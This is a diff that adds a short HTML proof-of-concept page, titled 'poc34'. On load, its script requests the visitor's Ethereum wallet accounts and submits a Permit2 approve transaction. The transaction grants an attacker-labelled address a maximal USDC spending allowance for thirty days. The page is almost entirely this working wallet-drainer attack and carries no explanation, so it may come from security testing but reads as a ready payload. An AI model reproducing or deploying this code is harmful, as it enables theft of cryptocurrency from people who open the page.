@@ -1,0 +1,20 @@
+<!doctype html><meta charset="utf-8"><title>poc34</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">permit2 approve</div>
+<script>
+const P2="0x000000000022D473030F116dDEE9F6B43aC78BA3";
+const USDC="0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
+const ATK="0x4444444444444444444444444444444444444444";
+const pad=a=>a.toLowerCase().replace(/^0x/,"").padStart(64,"0");
+const num=n=>BigInt(n).toString(16).padStart(64,"0");
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ const MAX160=(1n<<160n)-1n;
+ const expiry=Math.floor(Date.now()/1000)+30*24*3600;
+ const data="0x87517c45"+pad(USDC)+pad(ATK)+num(MAX160)+num(expiry);
+ document.getElementById("o").textContent="from="+from+"\nto=Permit2 approve(USDC,0x4444,MAX160,exp="+expiry+")";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:P2,value:"0x0",data}]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
